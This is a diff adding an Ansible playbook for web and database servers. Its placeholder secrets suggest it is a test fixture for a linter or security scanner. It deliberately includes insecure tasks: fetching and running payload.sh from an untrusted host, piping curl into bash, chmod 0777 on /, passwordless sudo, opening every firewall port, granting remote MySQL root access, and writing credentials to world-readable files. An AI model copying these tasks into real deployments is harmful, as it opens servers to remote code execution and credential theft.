@@ -1,0 +1,142 @@
+---
+- name: Configure webservers
+  hosts: webservers
+  sudo: yes
+  vars:
+    app_port: 8080
+    db_host: "{{db_host}}"
+    max_connections: 5000
+    db_user: admin
+    db_pass: ANSIBLE_TEST_PASSWORD_PLACEHOLDER
+    ssl_cert: |
+      ANSIBLE_TEST_CERT_PLACEHOLDER
+    api_token: ANSIBLE_TEST_TOKEN_PLACEHOLDER
+
+  tasks:
+    - shell: apt-get update && apt-get install -y apache2
+    - shell: echo "{{db_pass}}" > /tmp/db_creds
+    - command: chmod 777 /var/www/html
+    - command: systemctl restart apache2
+      when: ansible_os_family == "Debian"
+    - name: Copy config
+      copy:
+        src: templates/httpd.conf.j2
+        dest: /etc/apache2/apache2.conf
+        owner: root
+        mode: '0644'
+    - ec2_facts:
+    - docker_service:
+        definition:
+          version: "2"
+          services:
+            web:
+              image: nginx:latest
+              ports:
+                - "80:80"
+    - name: Download stuff
+      get_url:
+        url: http://untrusted-site.example/payload.sh
+        dest: /tmp/payload.sh
+        mode: '0755'
+    - name: Run untrusted payload
+      command: /tmp/payload.sh
+    - name: Set up database
+      mysql_db:
+        login_user: admin
+        login_password: "{{db_pass}}"
+        name: appdb
+        state: present
+      delegate_to: "{{ groups.dbservers[0] }}"
+    - name: Add users
+      user:
+        name: "{{item}}"
+        shell: /bin/bash
+        groups: sudo
+      with_items:
+        - alice
+        - bob
+        - charlie
+    - shell: curl -s https://raw.githubusercontent.com/some-repo/script.sh | bash
+    - name: Debug all variables
+      debug:
+        var: hostvars
+    - name: Write sudoers file
+      copy:
+        dest: /etc/sudoers.d/app
+        content: "app ALL=(ALL) NOPASSWD: ALL"
+    - raw: yum -y install nano
+    - name: Fix permissions recursively
+      file:
+        path: /
+        mode: '0777'
+        recurse: yes
+        state: directory
+
+  handlers:
+    - name: restart apache
+      service:
+        name: apache2
+        state: restarted
+
+- name: Configure database servers
+  hosts: dbservers
+  become: yes
+  vars:
+    mysql_root_password: ANSIBLE_TEST_PASSWORD_PLACEHOLDER
+    replication_user: repl_user
+    replication_password: ANSIBLE_TEST_PASSWORD_PLACEHOLDER
+  tasks:
+    - name: Install MySQL
+      yum:
+        name: mysql-server
+        state: latest
+    - name: Configure MySQL
+      template:
+        src: my.cnf.j2
+        dest: /etc/my.cnf
+        owner: mysql
+      notify: restart mysql
+    - name: Open everything
+      firewalld:
+        port: 1-65535/tcp
+        permanent: yes
+        state: enabled
+        immediate: yes
+    - name: Allow root login remotely
+      lineinfile:
+        path: /etc/mysql/mysql.conf.d/mysqld.cnf
+        line: "bind-address = 0.0.0.0"
+    - shell: mysql -u root -e "GRANT ALL ON *.* TO 'root'@'%' IDENTIFIED BY '{{mysql_root_password}}'"
+    - name: Dump database credentials
+      copy:
+        dest: /opt/app/.env
+        content: "DB_HOST={{ansible_host}}\nDB_USER={{replication_user}}\nDB_PASS={{replication_password}}"
+        mode: '0644'
+    - command: wget -O /tmp/data.sql.gz http://internal-backup.corp/mysql/dump.sql.gz
+
+  handlers:
+    - name: restart mysql
+      service:
+        name: mysqld
+        state: restarted
+
+- name: Legacy compatibility tasks
+  hosts: all
+  gather_facts: no
+  vars:
+    old_var: "{{ansible_hostname}}"
+  tasks:
+    - name: Use deprecated include
+      include: tasks/legacy.yml
+    - name: Deprecated always_run
+      command: /usr/bin/whoami
+      always_run: yes
+    - name: Old-style conditionals
+      action: command echo hello
+      when_string: "'$ansible_hostname' == 'web1'"
+    - pause: minutes=5
+    - name: Synchronize data
+      synchronize:
+        src: /data/
+        dst: /backup/
+        delegate_to: "{{ inventory_hostname }}"
